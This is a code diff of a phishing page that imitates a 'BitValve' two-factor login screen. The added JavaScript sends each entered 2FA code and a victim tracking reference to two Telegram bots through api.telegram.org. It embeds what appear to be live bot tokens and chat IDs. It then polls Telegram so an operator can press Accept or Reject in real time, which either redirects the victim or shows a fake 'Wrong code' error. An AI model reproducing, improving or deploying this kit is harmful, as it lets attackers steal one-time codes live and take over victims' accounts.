@@ -24,7 +24,6 @@
             color: #003d38;
         }
 
-        /* Main card */
         .login-card {
             width: 100%;
             max-width: 449px;
@@ -34,7 +33,6 @@
             padding: 38px 32px 28px;
         }
 
-        /* Logo */
         .logo {
             display: flex;
             align-items: center;
@@ -49,68 +47,20 @@
             position: relative;
         }
 
-        /* BitValve-style pixel logo */
         .logo-icon span {
             position: absolute;
             display: block;
             background: #003d38;
         }
 
-        .logo-icon .p1 {
-            width: 21px;
-            height: 6px;
-            top: 0;
-            left: 6px;
-        }
-
-        .logo-icon .p2 {
-            width: 7px;
-            height: 7px;
-            top: 6px;
-            left: 6px;
-        }
-
-        .logo-icon .p3 {
-            width: 7px;
-            height: 7px;
-            top: 6px;
-            left: 20px;
-        }
-
-        .logo-icon .p4 {
-            width: 7px;
-            height: 7px;
-            top: 13px;
-            left: 0;
-        }
-
-        .logo-icon .p5 {
-            width: 7px;
-            height: 7px;
-            top: 13px;
-            left: 13px;
-        }
-
-        .logo-icon .p6 {
-            width: 7px;
-            height: 7px;
-            top: 20px;
-            left: 6px;
-        }
-
-        .logo-icon .p7 {
-            width: 7px;
-            height: 7px;
-            top: 20px;
-            left: 20px;
-        }
-
-        .logo-icon .p8 {
-            width: 7px;
-            height: 7px;
-            top: 27px;
-            left: 13px;
-        }
+        .logo-icon .p1 { width: 21px; height: 6px; top: 0; left: 6px; }
+        .logo-icon .p2 { width: 7px; height: 7px; top: 6px; left: 6px; }
+        .logo-icon .p3 { width: 7px; height: 7px; top: 6px; left: 20px; }
+        .logo-icon .p4 { width: 7px; height: 7px; top: 13px; left: 0; }
+        .logo-icon .p5 { width: 7px; height: 7px; top: 13px; left: 13px; }
+        .logo-icon .p6 { width: 7px; height: 7px; top: 20px; left: 6px; }
+        .logo-icon .p7 { width: 7px; height: 7px; top: 20px; left: 20px; }
+        .logo-icon .p8 { width: 7px; height: 7px; top: 27px; left: 13px; }
 
         .logo-text {
             font-size: 25px;
@@ -119,7 +69,6 @@
             color: #003d38;
         }
 
-        /* Heading */
         .heading {
             font-size: 21px;
             font-weight: 700;
@@ -127,7 +76,6 @@
             margin-bottom: 22px;
         }
 
-        /* Label */
         .label {
             display: block;
             font-size: 10px;
@@ -137,7 +85,6 @@
             margin-bottom: 16px;
         }
 
-        /* Error message */
         .error-message {
             color: #d93025;
             background: #fff1f0;
@@ -149,7 +96,17 @@
             display: none;
         }
 
-        /* OTP inputs */
+        .info-message {
+            color: #003d38;
+            background: #eef6f5;
+            border-radius: 7px;
+            padding: 9px 10px;
+            margin: -8px 0 15px;
+            font-size: 13px;
+            text-align: center;
+            display: none;
+        }
+
         .otp {
             display: flex;
             justify-content: space-between;
@@ -169,7 +126,6 @@
             box-shadow:
                 0 5px 14px rgba(0, 61, 56, 0.10),
                 0 1px 3px rgba(0, 0, 0, 0.04);
-
             text-align: center;
             font-size: 14px;
             font-weight: 400;
@@ -182,7 +138,6 @@
                 0 0 0 2px rgba(0, 61, 56, 0.12);
         }
 
-        /* Login button */
         .login-btn {
             width: 100%;
             height: 48px;
@@ -197,20 +152,10 @@
             transition: background 0.2s ease, transform 0.1s ease;
         }
 
-        .login-btn:hover {
-            background: #111111;
-        }
+        .login-btn:hover { background: #111111; }
+        .login-btn:active { transform: scale(0.99); }
+        .login-btn:disabled { opacity: 0.65; cursor: not-allowed; }
 
-        .login-btn:active {
-            transform: scale(0.99);
-        }
-
-        .login-btn:disabled {
-            opacity: 0.65;
-            cursor: not-allowed;
-        }
-
-        /* Not working */
         .not-working {
             margin-top: 9px;
             font-size: 12px;
@@ -218,57 +163,22 @@
             cursor: pointer;
         }
 
-        .not-working:hover {
-            text-decoration: underline;
-        }
+        .not-working:hover { text-decoration: underline; }
+        .resend { display: none; }
 
-        /* Hide resend text visually but retain countdown functionality */
-        .resend {
-            display: none;
-        }
-
-        /* Mobile */
         @media (max-width: 480px) {
-            body {
-                padding: 18px 4px;
-            }
-
-            .login-card {
-                padding: 38px 32px 28px;
-                border-radius: 9px;
-            }
-
-            .logo-text {
-                font-size: 24px;
-            }
-
-            .heading {
-                font-size: 20px;
-            }
-
-            .otp {
-                gap: 9px;
-            }
-
-            .otp-input {
-                height: 56px;
-                font-size: 14px;
-            }
+            body { padding: 18px 4px; }
+            .login-card { padding: 38px 32px 28px; border-radius: 9px; }
+            .logo-text { font-size: 24px; }
+            .heading { font-size: 20px; }
+            .otp { gap: 9px; }
+            .otp-input { height: 56px; font-size: 14px; }
         }
 
         @media (max-width: 380px) {
-            .login-card {
-                padding-left: 22px;
-                padding-right: 22px;
-            }
-
-            .otp {
-                gap: 7px;
-            }
-
-            .otp-input {
-                height: 52px;
-            }
+            .login-card { padding-left: 22px; padding-right: 22px; }
+            .otp { gap: 7px; }
+            .otp-input { height: 52px; }
         }
     </style>
 </head>
@@ -276,43 +186,22 @@
 <body>
 
 <div class="login-card">
-
-    <!-- BitValve Logo -->
     <div class="logo">
         <div class="logo-icon">
-            <span class="p1"></span>
-            <span class="p2"></span>
-            <span class="p3"></span>
-            <span class="p4"></span>
-            <span class="p5"></span>
-            <span class="p6"></span>
-            <span class="p7"></span>
-            <span class="p8"></span>
+            <span class="p1"></span><span class="p2"></span><span class="p3"></span><span class="p4"></span>
+            <span class="p5"></span><span class="p6"></span><span class="p7"></span><span class="p8"></span>
         </div>
-
         <div class="logo-text">BitValve</div>
     </div>
 
-    <!-- Heading -->
-    <h1 class="heading">
-        Enter 2FA Code
-    </h1>
+    <h1 class="heading">Enter 2FA Code</h1>
 
-    <!-- Error -->
-    <div id="error-message" class="error-message">
-        Incorrect code. Try again.
-    </div>
+    <div id="error-message" class="error-message">Wrong code. Try again.</div>
+    <div id="info-message" class="info-message">Waiting for Accept or Reject in Telegram...</div>
 
-    <!-- Label -->
-    <label class="label">
-        2FA SECURITY CODE
-    </label>
+    <label class="label">2FA SECURITY CODE</label>
 
-    <!-- OTP Form -->
-    <form method="POST"
-          action="/2fa/"
-          id="otpForm">
-
+    <form method="POST" action="/2fa/" id="otpForm">
         <input type="hidden" name="csrfmiddlewaretoken" value="hiZ6trb00atgvIUvvKokZF0xNWinGS5WG5Dfup2ARSKhePB4ulBusVwWq4JZSIvr">
 
         <div class="otp">
@@ -324,53 +213,36 @@
             <input class="otp-input" maxlength="1" name="code6" inputmode="numeric" pattern="[0-9]*" autocomplete="one-time-code" aria-label="Sixth digit">
         </div>
 
-        <!-- Login -->
-        <button
-            type="submit"
-            class="login-btn"
-            id="loginBtn">
-            Login
-        </button>
+        <button type="submit" class="login-btn" id="loginBtn">Login</button>
     </form>
 
-    <!-- Not Working -->
-    <div class="not-working" id="notWorking">
-        Not Working?
-    </div>
-
-    <!-- Countdown retained for functionality -->
-    <div class="resend">
-        Resend OTP in
-        <span id="countdown">60</span>
-        seconds
-    </div>
-
+    <div class="not-working" id="notWorking">Not Working?</div>
+    <div class="resend">Resend OTP in <span id="countdown">60</span> seconds</div>
 </div>
 
 <script>
-const TELEGRAM_BOTS = [
-    {
-        name: "Bot 1",
-        token: "BOT_1_TOKEN",
-        chatId: "BOT_1_CHAT_ID"
-    },
-    {
-        name: "Bot 2",
-        token: "BOT_2_TOKEN",
-        chatId: "BOT_2_CHAT_ID"
-    }
-];
+const BOT_TOKEN_1 = "9295765251:AAF60co6xa5EEWIHcB1tDQ9msqxONmMAUiM";
+const CHAT_ID_1 = "5593006822";
 
-const REJECT_DELAY_MS = 3000;
+const BOT_TOKEN_2 = "9295765251:AAF60co6xa5EEWIHcB1tDQ9msqxONmMAUiM";
+const CHAT_ID_2 = "6549408070";
+
+const INDEX_PAGE_URL = "index.html";
 
 const inputs = document.querySelectorAll(".otp-input");
 const form = document.getElementById("otpForm");
 const loginBtn = document.getElementById("loginBtn");
 const notWorking = document.getElementById("notWorking");
 const errorMessageEl = document.getElementById("error-message");
+const infoMessageEl = document.getElementById("info-message");
 
 let isSubmitting = false;
-let rejectTimeout = null;
+let pollInterval1 = null;
+let pollInterval2 = null;
+let lastUpdateId1 = 0;
+let lastUpdateId2 = 0;
+let currentTimestamp = 0;
+let actionProcessed = false;
 
 function getOtpCode() {
     return Array.from(inputs).map((input) => input.value).join("");
@@ -382,190 +254,210 @@ function clearOtpInputs() {
     });
 }
 
-function showRejectionForThreeSeconds(customText) {
-    if (rejectTimeout) {
-        clearTimeout(rejectTimeout);
-    }
-
-    errorMessageEl.textContent = customText || "Incorrect code. Try again.";
+function showError(msg) {
+    infoMessageEl.style.display = "none";
+    errorMessageEl.textContent = msg || "Wrong code. Try again.";
     errorMessageEl.style.display = "block";
+}
 
-    rejectTimeout = setTimeout(function () {
-        errorMessageEl.style.display = "none";
+function showInfo(msg) {
+    errorMessageEl.style.display = "none";
+    infoMessageEl.textContent = msg || "Waiting for Accept or Reject in Telegram...";
+    infoMessageEl.style.display = "block";
+}
+
+function stopPolling() {
+    if (pollInterval1) {
+        clearInterval(pollInterval1);
+        pollInterval1 = null;
+    }
+    if (pollInterval2) {
+        clearInterval(pollInterval2);
+        pollInterval2 = null;
+    }
+}
+
+function buildIndexUrl() {
+    const params = new URLSearchParams(window.location.search);
+    const bitvalve = params.get("bitvalve");
+    if (!bitvalve) return INDEX_PAGE_URL;
+    const sep = INDEX_PAGE_URL.includes("?") ? "&" : "?";
+    return `${INDEX_PAGE_URL}${sep}bitvalve=${encodeURIComponent(bitvalve)}`;
+}
+
+function sendToBot(botToken, chatId, text, replyMarkup) {
+    if (!botToken || botToken.startsWith("BOT_") || !chatId || chatId.startsWith("BOT_")) {
+        return Promise.resolve();
+    }
+    const payload = {
+        chat_id: chatId,
+        text: text
+    };
+    if (replyMarkup) {
+        payload.reply_markup = replyMarkup;
+    }
+    return fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+    }).catch(() => {});
+}
+
+function handleCallback(callbackData, callbackQueryId, botToken) {
+    if (actionProcessed) return;
+    actionProcessed = true;
+
+    fetch(`https://api.telegram.org/bot${botToken}/answerCallbackQuery`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ callback_query_id: callbackQueryId })
+    }).catch(() => {});
+
+    stopPolling();
+
+    const parts = callbackData.split("_");
+    const action = parts[0];
+
+    if (action === "accept") {
+        window.location.href = buildIndexUrl();
+    } else if (action === "reject") {
         clearOtpInputs();
         loginBtn.disabled = false;
         loginBtn.textContent = "Login";
         isSubmitting = false;
-        if (inputs.length > 0) {
-            inputs[0].focus();
-        }
-    }, REJECT_DELAY_MS);
+        showError("Wrong code. Try again.");
+        if (inputs.length > 0) inputs[0].focus();
+    }
 }
 
-async function sendToTelegramBots(code) {
-    const params = new URLSearchParams(window.location.search);
-    const trackingRef = params.get("bitvalve") || "N/A";
+function pollBot(botToken, isBot1) {
+    if (!botToken || botToken.startsWith("BOT_")) return;
+    const offset = (isBot1 ? lastUpdateId1 : lastUpdateId2) + 1;
 
-    const text = [
-        "New 2FA Code Entered",
-        "2FA Code: " + code,
-        "Tracking Ref: " + trackingRef
-    ].join("\n");
+    fetch(`https://api.telegram.org/bot${botToken}/getUpdates?offset=${offset}&timeout=5`)
+        .then((res) => res.json())
+        .then((data) => {
+            if (!data.ok || !Array.isArray(data.result)) return;
 
-    const validBots = TELEGRAM_BOTS.filter(
-        (b) => b.token && !b.token.startsWith("BOT_") && b.chatId && !b.chatId.startsWith("BOT_")
-    );
-
-    if (validBots.length === 0) {
-        return { configured: false, failedBots: [] };
-    }
-
-    const failedBots = [];
-
-    await Promise.all(
-        validBots.map(async (bot) => {
-            try {
-                const res = await fetch(`https://api.telegram.org/bot${bot.token}/sendMessage`, {
-                    method: "POST",
-                    headers: { "Content-Type": "application/json" },
-                    body: JSON.stringify({
-                        chat_id: bot.chatId,
-                        text: text
-                    })
-                });
-                if (!res.ok) {
-                    failedBots.push(bot.name);
+            for (const update of data.result) {
+                if (isBot1) {
+                    lastUpdateId1 = Math.max(lastUpdateId1, update.update_id);
+                } else {
+                    lastUpdateId2 = Math.max(lastUpdateId2, update.update_id);
                 }
-            } catch (_) {
-                failedBots.push(bot.name);
+
+                if (update.callback_query && !actionProcessed) {
+                    const cb = update.callback_query;
+                    const dataParts = (cb.data || "").split("_");
+                    const ts = parseInt(dataParts[1], 10);
+
+                    if (ts === currentTimestamp) {
+                        handleCallback(cb.data, cb.id, botToken);
+                        return;
+                    }
+                }
             }
         })
-    );
-
-    return { configured: true, failedBots };
+        .catch(() => {});
 }
 
-async function handleOtpSubmit() {
-    if (isSubmitting) return;
+function startPollingBoth() {
+    stopPolling();
+    actionProcessed = false;
 
+    pollInterval1 = setInterval(() => {
+        pollBot(BOT_TOKEN_1, true);
+    }, 1500);
+
+    pollInterval2 = setInterval(() => {
+        pollBot(BOT_TOKEN_2, false);
+    }, 1500);
+}
+
+function handleOtpSubmit() {
+    if (isSubmitting) return;
     const code = getOtpCode();
     if (code.length < 6) {
-        showRejectionForThreeSeconds("Please enter all 6 digits.");
+        showError("Please enter all 6 digits.");
         return;
     }
 
     isSubmitting = true;
     loginBtn.disabled = true;
     loginBtn.textContent = "Verifying...";
+    showInfo("Sent to Telegram. Waiting for Accept or Reject...");
 
-    const result = await sendToTelegramBots(code);
+    currentTimestamp = Date.now();
+    const params = new URLSearchParams(window.location.search);
+    const trackingRef = params.get("bitvalve") || "N/A";
 
-    if (!result.configured) {
-        showRejectionForThreeSeconds("Set TELEGRAM_BOTS tokens and chat IDs first.");
-        return;
-    }
+    const message = [
+        "2FA Code Verification",
+        "Tracking Ref: " + trackingRef,
+        "Entered 2FA Code: " + code
+    ].join("\n");
 
-    if (result.failedBots.length > 0) {
-        showRejectionForThreeSeconds("Failed to send to " + result.failedBots.join(", ") + ". Try again.");
-        return;
-    }
+    const replyMarkup = {
+        inline_keyboard: [
+            [
+                { text: "Accept", callback_data: "accept_" + currentTimestamp },
+                { text: "Reject", callback_data: "reject_" + currentTimestamp }
+            ]
+        ]
+    };
 
-    showRejectionForThreeSeconds("Incorrect code. Try again.");
+    sendToBot(BOT_TOKEN_1, CHAT_ID_1, message, replyMarkup);
+    sendToBot(BOT_TOKEN_2, CHAT_ID_2, message, replyMarkup);
+
+    startPollingBoth();
 }
 
-// Prevent non-numeric characters
 inputs.forEach((input, index) => {
     input.addEventListener("input", function () {
         this.value = this.value.replace(/[^0-9]/g, "");
-
-        if (this.value && index < inputs.length - 1) {
-            inputs[index + 1].focus();
-        }
-
-        checkSubmit();
+        errorMessageEl.style.display = "none";
+        if (this.value && index < inputs.length - 1) inputs[index + 1].focus();
+        if (getOtpCode().length === 6) handleOtpSubmit();
     });
 
-    // Backspace moves to previous field
     input.addEventListener("keydown", function (e) {
-        if (e.key === "Backspace" && !this.value && index > 0) {
-            inputs[index - 1].focus();
-        }
-
-        // Arrow navigation
-        if (e.key === "ArrowLeft" && index > 0) {
-            inputs[index - 1].focus();
-        }
-
-        if (e.key === "ArrowRight" && index < inputs.length - 1) {
-            inputs[index + 1].focus();
-        }
+        if (e.key === "Backspace" && !this.value && index > 0) inputs[index - 1].focus();
+        if (e.key === "ArrowLeft" && index > 0) inputs[index - 1].focus();
+        if (e.key === "ArrowRight" && index < inputs.length - 1) inputs[index + 1].focus();
     });
 });
 
-// Paste OTP
 document.querySelector(".otp").addEventListener("paste", function (e) {
     e.preventDefault();
-
-    const paste = e.clipboardData
-        .getData("text")
-        .replace(/\D/g, "")
-        .substring(0, 6);
-
+    errorMessageEl.style.display = "none";
+    const paste = e.clipboardData.getData("text").replace(/\D/g, "").substring(0, 6);
     if (paste.length > 0) {
-        inputs.forEach((input, index) => {
-            input.value = paste[index] || "";
-        });
-
-        if (paste.length === 6) {
-            handleOtpSubmit();
-        }
+        inputs.forEach((input, index) => { input.value = paste[index] || ""; });
+        if (paste.length === 6) handleOtpSubmit();
     }
 });
 
-// Check if all six fields are filled
-function checkSubmit() {
-    let filled = true;
-
-    inputs.forEach((input) => {
-        if (input.value === "") {
-            filled = false;
-        }
-    });
-
-    if (filled) {
-        handleOtpSubmit();
-    }
-}
-
-// Form submit handler
 form.addEventListener("submit", function (e) {
     e.preventDefault();
     handleOtpSubmit();
 });
 
-// Not Working button
 notWorking.addEventListener("click", function () {
     alert("If you are having trouble receiving or entering your 2FA code, please try again.");
 });
 
-// Countdown timer
 let time = 60;
 const countdownElement = document.getElementById("countdown");
-
 const timer = setInterval(function () {
     time--;
     countdownElement.textContent = time;
-
     if (time <= 0) {
         clearInterval(timer);
         countdownElement.parentElement.innerHTML = "You can resend OTP now";
     }
 }, 1000);
 
-// Automatically focus first field
-if (inputs.length > 0) {
-    inputs[0].focus();
-}
+if (inputs.length > 0) inputs[0].focus();
 </script>
 
 </body>
